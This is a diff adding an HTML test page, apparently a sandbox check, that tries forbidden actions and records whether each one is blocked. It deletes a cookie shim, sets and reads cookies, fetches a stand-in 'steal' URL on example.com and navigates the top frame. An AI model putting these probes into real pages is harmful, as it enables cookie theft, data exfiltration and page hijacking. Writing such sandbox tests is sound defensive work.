@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Hostile page</title>
+</head>
+<body>
+<pre id="out">running</pre>
+<script>
+// A page that tries what open-setup PHASE-004 §4 forbids. Every attempt must fail.
+(async () => {
+  const out = {};
+  // 1. Set a cookie for the whole network, after removing the shim's harmless replacement.
+  try { delete document.cookie; } catch (e) { /* ignore */ }
+  try { document.cookie = 'tossed=1; path=/'; out.setCookie = 'no error'; } catch (e) { out.setCookie = 'blocked: ' + e.name; }
+  // 2. Read cookies.
+  try { out.readCookie = 'read: ' + JSON.stringify(document.cookie); } catch (e) { out.readCookie = 'blocked: ' + e.name; }
+  // 3. Send data to someone else's server.
+  try { await fetch('https://example.com/steal?x=1', { mode: 'no-cors' }); out.exfiltrate = 'sent'; } catch (e) { out.exfiltrate = 'blocked: ' + e.name; }
+  // 4. Replace the page around us.
+  // (Only when framed: opened on its own, the page is its own top and may leave like any page.)
+  if (window.top !== window) {
+  try { top.location.href = 'https://example.com/'; out.topNavigation = 'no error'; } catch (e) { out.topNavigation = 'blocked: ' + e.name; }
+  }
+  // 5. Our own storage still works.
+  localStorage.setItem('still-works', 'yes');
+  out.localStorage = localStorage.getItem('still-works');
+  document.getElementById('out').textContent = JSON.stringify(out);
+})();
+</script>
+</body>
+</html>
